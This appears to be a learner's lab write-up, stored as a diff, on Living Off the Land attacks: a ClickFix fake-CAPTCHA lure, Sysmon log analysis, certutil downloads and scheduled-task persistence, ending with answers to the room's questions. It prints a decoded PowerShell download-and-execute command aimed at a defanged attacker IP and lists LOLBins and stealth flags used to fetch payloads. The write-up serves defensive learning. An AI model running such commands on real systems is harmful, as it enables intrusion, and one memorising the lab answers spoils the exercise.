@@ -1,0 +1,86 @@
+Learn what Living Off the Land (LOTL) attacks are, then help McSkidy investigate an attacker abusing it to stay under the radar.
+
+Learning Objectives
+By the end of this room, you will be able to:
+
+Understand what Living Off the Land (LOTL) is and why attackers abuse trusted Windows tools (LOLBins) instead of custom malware.
+Learn why LOTL attacks evade traditional antivirus and blend into normal admin activity.
+Analyze Sysmon logs to reconstruct a fileless attack chain from execution to download to persistence.
+Living Off the Land (LOTL): using legitimate, pre-installed, trusted operating system processes, often called LOLBins (Living Off the Land Binaries), to execute malicious code, move inside the network, or exfiltrate data, instead of bringing in custom malware. It’s exactly the kind of quiet, patient tradecraft you’d expect from advanced attackers,
+
+LOLBINS : Using Windows tool to abuse Windows
+
+Why it works so well against defenses:
+
+The process is digitally signed by Microsoft, or a trusted vendor. This can lure defenders into thinking that the execution is fully legitimate due to that signature.
+Traditional AV is signature-based. It looks for known-bad files, not known-good tools being misused.
+The activity blends into normal admin noise. The same tools system admins use for legitimate work (PowerShell, Command Prompt (CMD), Scheduled Tasks, certutil, rundll32, etc.).
+It leaves less forensic residue. No new executable to reverse-engineer, especially in fileless/memory-only attacks.
+This doesn’t mean it’s undetectable; it means detection has to shift from “is this file bad?” to”is this normal tool being used in an abnormal way?”. That shift in thinking is exactly what McSkidy needs right now, with the generator burning fuel and the clock running.
+
+From Phishing to Living Off the Land Execution
+It starts, as most intrusions do, with a phishing email, and this one is personal. Marge Reeves received the same town-wide “Winter Paid Leave Program” email as everyone else, but hers came with a link to “confirm” the details: a Wareville Paid Leave Claim Portal page asking her to verify she’s human before viewing her payout confirmation.
+
+The page shows what looks like an ordinary CAPTCHA: a checkbox reading “Verify you are human”. Clicking it doesn’t solve anything. It runs JavaScript code that silently copies a PowerShell command to Marge’s clipboard, then swaps in “Additional verification required” instructions:
+
+This is ClickFix. A fake-CAPTCHA with a “paste-and-run” social engineering technique. There’s no exploit or malicious attachment for a mail gateway or AV to flag. Marge does exactly what the page says, and in doing so, runs the attacker’s command herself, in her own user context, via the Windows Run dialog (Win + R). To make things worse, Marge is using the Administrator account for her daily work, so the payload runs in this context.
+
+If you want to test by yourself, on the lab machine, there is a replica of the attacker’s website under the Wareville Rewards file on the Desktop.
+
+Investigating the Living Off the Land Execution
+Now that you understand how the attacker tricked Marge, we can start investigating what was executed on her machine. On the Windows host, open the event log file task3-logs.evtx on the Desktop screen. Inside this file we can see Sysmon event logs related to a process execution (Event ID 1) and a network connection executed by this same process (Event ID 3).
+
+Let’s start by opening the Event ID 1 (process creation) event:
+
+As you observed, the PowerShell process executed an encoded command that we can’t read! This is a Base64 encoded command. You can decode it using tools, such as CyberChef using the recipe “From Base64” followed by “Decode Text” with the UTF-16LE (1200) encoding. After decoding it you should see the following command:
+
+IEX (New-Object Net.WebClient).DownloadString('hxxp://179[.]197[.]236[.]7/update.ps1')
+Note: The URL above was defanged.
+
+This is a classic PowerShell download. In plain terms, the code reaches out to the internet, grabs a code file, and runs it immediately. It hands that script to a command called Invoke-Expression (or IEX for short), which runs everything straight from the computer's memory.
+Now, by opening the Event ID 3, you can confirm that the PowerShell command was successfully executed and made a network connection to the GET Bandits malicious server:
+
+Since the code is never saved as a file on the hard drive, a normal antivirus that checks files has nothing to catch. Before moving forward, let’s review the signals you have spotted:
+
+SignalWhy it mattersexplorer.exe spawning powershell.exeCommon, legitimate-looking process relationship. But, in this case, it means a copy-pasted PowerShell command in the Win + R window. -EncodedCommand/ -enc/-ecObfuscates commands from log review and simple string-matching detections.-w hidden, -nopAttacker hiding the window, keeping it silent and not letting the user see what is being executed in the background.IEX (...).DownloadString(...)Fileless download-and-execute. The code never lands on disk.
+
+Downloading Files with LOLBins
+The update.ps1 code the attackers used has only one job: to fetch the real second stage of the attack. To do this, it uses another LOLBin called certutil.exe. This is a normal Windows tool meant for working with certificates, but it also happens to be able to download files using a parameter called -urlcache. Attackers love tricks like this because the tool is already on the system and looks harmless, so it rarely raises alarms.
+
+But certutil.exe is just one way to download files with a LOLBin. There are several other legitimate Windows tools that can do the same thing, such as:
+
+bitsadmin.exe: a tool for managing background file transfers (like Windows updates), which can be told to download a file from a web address.
+curl.exe: a legitimate download tool built into Windows, commonly used to grab files from websites.
+mshta.exe: designed to run HTML application files, but it can fetch and execute content straight from a URL.
+Investigating the Malicious Download
+Open the event log file task4-logs.evtx on the Desktop screen. Inside this file we can see Sysmon event logs related to the process execution (Event ID 1), the network connection executed by this same process (Event ID 3), and the file download in the host (Event ID 11).
+
+Start with the Sysmon Event ID 1 (Process Creation) log event:
+
+Seconds later, the same process successfully made a network connection. Look at the Sysmon Event ID 3 (Network Connection) log event:
+
+Lastly, a file was created in the system, matching the target file in the attacker’s web server, indicating the file download was successful. Look at the Sysmon Event ID 11 (File Created) log event:
+
+certutil.exe is genuinely used by legitimate sysadmins. If you only look at the process name, you will never suspect that this can be an attack. You need the combination of parent process, arguments, and destination address to make the call and spot the attacker using a legitimate tool to download their malicious code.
+
+Keeping Access Using LOLBins
+With stage2.exe staged in C:\Windows\, the GET Bandits need it to survive a reboot or a cleanup attempt. This is called persistence, and to achieve it they register a scheduled task, another everyday admin tool disguised to blend in.
+
+A scheduled task is just a job Windows runs automatically at a set time or event, like when the computer starts up or a user logs in. Windows and businesses use them constantly for harmless things like nightly backups. The catch is that attackers can create their own task to quietly relaunch their malware, so even after a reboot or a kill, it simply starts back up.
+
+Investigating the Malicious Scheduled Task
+Open the event log file task5-logs.evtx on the Desktop screen. Inside this file we can see Sysmon event logs related to the process execution (Use a filter to show logs with Event ID 1).
+
+As you can see below, the attacker created a scheduled task, with a similar name to a legitimate Windows update process, to run every time a user logs on:
+
+Wrapping it up And How this attack happens we see an demo
+
+Phishing with Fake CAPTCHA
+Base64 encoded Powershell command download
+Certutil to malware download
+Persistance with scheduled tasks
+Answer for the questions
+
+What native Windows utility is used to establish persistence in this stage? →schtasks.exe
+
+What user context does the scheduled task run as? →SYSTEM → its powerfull in Windows
